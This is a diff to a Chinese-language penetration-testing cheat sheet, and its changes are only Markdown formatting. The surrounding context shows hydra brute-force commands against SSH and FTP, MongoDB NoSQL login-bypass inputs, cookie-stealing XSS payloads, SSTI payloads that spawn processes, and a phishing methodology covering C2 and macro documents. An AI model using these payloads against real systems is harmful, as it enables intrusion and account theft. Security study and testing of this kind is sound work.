@@ -47,7 +47,7 @@ python3 spoofy.py -d cyberbotic.io
 ### 1.3 Google Dorks
 
 | 操作符 | 用途 | 示例 |
-| --------|------|------|
+| -------- | ------ | ------ |
 | `site:` | 限制搜索结果到特定网站 | `site:apple.com` |
 | `intitle:` | 标题中包含指定词 | `intitle:admin` |
 | `inurl:` | URL中包含指定词 | `inurl:admin` |
@@ -57,6 +57,7 @@ python3 spoofy.py -d cyberbotic.io
 | `数字范围` | 搜索数字范围 | `2020..2022` |
 
 **常用Dork组合**:
+
 ```
 site:target.com filetype:pdf intitle:confidential
 site:target.com inurl:admin
@@ -190,6 +191,7 @@ a.click();
 ```
 
 **Payload编码**:
+
 ```bash
 base64 -w0 payload.doc > encoded.txt
 ```
@@ -221,7 +223,7 @@ end run
 ### 3.3 钓鱼方法论
 
 | 阶段 | 操作 |
-| ------|------|
+| ------ | ------ |
 | 目标枚举 | LinkedIn/Google收集目标信息、邮件格式 |
 | 基础设施 | 域名注册、C2配置、邮箱准备 |
 | 载荷准备 | 木马文档(宏/模板注入/DDE)、HTML走私 |
@@ -255,6 +257,7 @@ snmpbulkwalk -c public -v2c {target_ip} .
 ### 4.2 认证攻击
 
 **爆破工具**:
+
 ```bash
 # SSH
 hydra -L user.txt -P pass.txt ssh://{target_ip}
@@ -295,6 +298,7 @@ hydra -L user.txt -P pass.txt ftp://{target_ip} -t 4
 ### 4.4 NoSQL注入
 
 **MongoDB示例**:
+
 ```
 # 绕过登录
 user[$ne]=xxxx&pass[$ne]=yyyy
@@ -314,6 +318,7 @@ user=admin&pass[$regex]=^c....$
 **三种类型**: 反射型、存储型、DOM型
 
 **Payload测试**:
+
 ```html
 "> <script>alert(document.cookie)</script>
 ';alert(document.cookie)//
@@ -330,7 +335,7 @@ user=admin&pass[$regex]=^c....$
 ### 4.7 模板注入 (SSTI)
 
 | 引擎 | 测试Payload | 利用 |
-| ------|------------|------|
+| ------ | ------------ | ------ |
 | Jinja2 (Python) | `{{7*7}}` → 49 | `{{"".__class__.__mro__[1].__subclasses__()...}}` |
 | Twig (PHP) | `{{7*7}}` → 7777777 | |
 | Pug/Jade (NodeJS) | `#{7*7}` → 49 | `#{root.process.mainModule.require('child_process').spawnSync('ls').stdout}` |
